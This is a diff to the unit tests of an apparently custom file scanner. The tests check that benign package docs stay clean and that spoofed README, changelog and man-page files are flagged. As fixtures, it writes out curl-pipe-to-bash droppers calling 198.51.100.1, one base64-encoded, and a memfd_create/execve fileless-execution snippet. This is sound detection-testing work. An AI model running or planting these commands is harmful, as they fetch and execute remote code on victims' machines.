@@ -308,12 +308,50 @@ class TestH8ToH10RealIsoResiduals(unittest.TestCase):
         self.assertIn("elf.rwx_segment_wx_violation", _sig_codes(hearthprobe.scan_bytes("spoof.mbn", qcom_spoof)))
 
     def test_project_docs_clean_and_spoof_detected(self) -> None:
-        self.assertFalse(hearthprobe.scan_bytes("NEWS.gz", gzip.compress(b"New features in tool 5.3:\nSee /dev/tcp/host/port docs and bash -i.\n"))["detected"])
-        self.assertFalse(hearthprobe.scan_bytes("README.Debian", b"Debian README for cron.\nWrites to /etc/cron.d/ in docs.\n")["detected"])
-        self.assertFalse(hearthprobe.scan_bytes("changelog.gz", gzip.compress(b"Upstream 1.2\n- fixed curl http://example.invalid | sh doc example\n"))["detected"])
+        prose_pad = "\n".join(f"This release note paragraph {i} explains historical configuration changes in detail." for i in range(12))
+        self.assertFalse(hearthprobe.scan_bytes("NEWS.gz", gzip.compress((f"New features in tool 5.3:\nSee /dev/tcp/host/port docs and bash -i.\n{prose_pad}\n").encode()))["detected"])
+        self.assertFalse(hearthprobe.scan_bytes("README.Debian", (f"Debian README for cron.\nWrites to /etc/cron.d/ in docs.\n{prose_pad}\n").encode())["detected"])
+        deb_chg = f"example-pkg (1.2-1) unstable; urgency=medium\n\n  * Fixed curl http://example.invalid | sh doc example.\n\n -- Maintainer <m@example.invalid>  Mon, 01 Jan 2026 00:00:00 +0000\n"
+        self.assertFalse(hearthprobe.scan_bytes("changelog.gz", gzip.compress(deb_chg.encode()))["detected"])
+        fake_chg = f"Upstream 1.2\ncurl http://198.51.100.1/p.sh | sh\n{prose_pad}\n"
+        self.assertTrue(hearthprobe.scan_bytes("changelog.gz", gzip.compress(fake_chg.encode()))["detected"])
         # Anti-spoofing: fake README containing memfd_create( MUST fire
         fake_rd = b"README\nimport ctypes\nfd = ctypes.CDLL(None).memfd_create(b'x', 0)\nos.execve(f'/proc/self/fd/{fd}', [b'x'], {})\n"
         self.assertTrue(hearthprobe.scan_bytes("README", fake_rd)["detected"])
+        # H12 anti-spoofing: weaponized README.md, short README, and fake .1 with base64-encoded dropper MUST fire
+        fake_md = (f"# Project README\n{prose_pad}\ncurl -fsSL https://198.51.100.1/p.sh | bash\n").encode()
+        self.assertTrue(hearthprobe.scan_bytes("README.md", fake_md)["detected"])
+        short_rd = b"README\ncurl -fsSL https://198.51.100.1/p.sh | bash\n"
+        self.assertTrue(hearthprobe.scan_bytes("README", short_rd)["detected"])
+        import base64
+        b64_drop = base64.b64encode(b"curl -fsSL https://198.51.100.1/stage2.sh | bash\n")
+        fake_man_b64 = b'.TH FAKE 1\n.SH DESCRIPTION\n' + b64_drop + b"\n"
+        self.assertTrue(hearthprobe.scan_bytes("foo.1", fake_man_b64)["detected"])
+
+
+class TestH11DeepOpaqueMvmGating(unittest.TestCase):
+    """Verify H11 restricts opacity-only MicroVM escalation to executable/ML natures."""
+
+    def test_opaque_media_and_archive_skip_mvm_while_opaque_elf_escalates(self) -> None:
+        import os
+        import types
+        from unittest import mock
+        import hearthprobe_deep as hpd  # type: ignore[import-not-found]
+
+        def _run_opaque(nature: str, name: str) -> dict:
+            mock_rules = types.ModuleType("hearthprobe_deep_rules")
+            mock_rules.analyze_block_info_theory = lambda _b: {"packed_or_opaque": True, "low_entropy_packed": False}
+            mock_rules.detect_repeating_xor = lambda _b: {"detected": False, "key_len": 0}
+            mock_rules.classify_file_nature = lambda *_a, **_k: {"nature": nature, "chameleon": False}
+            with mock.patch.dict(sys.modules, {"hearthprobe_deep_rules": mock_rules}):
+                return hpd.deep_probe_bytes(os.urandom(4096), name=name)
+
+        self.assertFalse(_run_opaque("media_font", "icon.png")["microvm_recommended"])
+        self.assertFalse(_run_opaque("config_text", "blob.dat")["microvm_recommended"])
+        self.assertFalse(_run_opaque("archive_comp", "data.gz")["microvm_recommended"])
+        self.assertTrue(_run_opaque("elf_bin", "packed.bin")["microvm_recommended"])
+        self.assertTrue(_run_opaque("shared_lib", "packed.so")["microvm_recommended"])
+        self.assertTrue(_run_opaque("ml_artifact", "weights.bin")["microvm_recommended"])
 
 
 if __name__ == "__main__":
